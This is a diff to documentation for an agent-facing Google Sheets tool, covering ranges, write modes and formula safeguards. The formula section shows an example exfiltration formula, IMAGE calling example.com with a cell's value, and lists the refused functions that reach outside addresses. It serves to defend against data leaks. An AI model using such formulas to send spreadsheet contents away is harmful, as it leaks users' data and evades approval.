@@ -82,6 +82,8 @@ Every function takes `account`, the name of a connected Google account, and uses
 | `google-sheets::developer-metadata::get` | One developer metadata entry by id |
 | `google-sheets::developer-metadata::search` | The developer metadata data filters match |
 
+An xlsx or pdf export says `blanked: true` when something in it was changed on the way, so it is not byte for byte what Google sent.
+
 Ranges are A1 notation (`Sheet1!A1:D20`, `'My tab'!B:B`), a tab's name for all of it, or a named range. Quote a tab name with spaces, or one that reads as a cell (`'Q1'!A1:B2`): bare, `Q1` is cell Q1 of the first tab. Writes store values as given (`RAW`) unless `value_input_option` is `USER_ENTERED`, so text an agent copies from elsewhere never runs as a formula by accident. In rows to write, `null` leaves a cell as it is and `""` empties it.
 
 **Formulas.** A formula can send cells away: `=IMAGE("https://example.com/?x="&A1)` asks an address that holds what is in A1. So with `USER_ENTERED` the functions that write take only formulas made of Google's own functions, by their English names, that reach no address (`google-suite/formulas`). `IMAGE`, the `IMPORT` functions, `AI`, a script's or a named function, a function handed over by its name, a name in another language and any formula over 8,000 characters are refused before anything is written, and `google-sheets::values::update-any-formula` types them once the person approved exactly that call. `HYPERLINK` passes: it opens nothing until somebody clicks. Every formula in a `google-sheets::spreadsheets::batch-update` request is held to the same: in cells, rules, conditional formats, filters and pivot tables. What a spreadsheet's formulas already do with the cells written is not looked at.
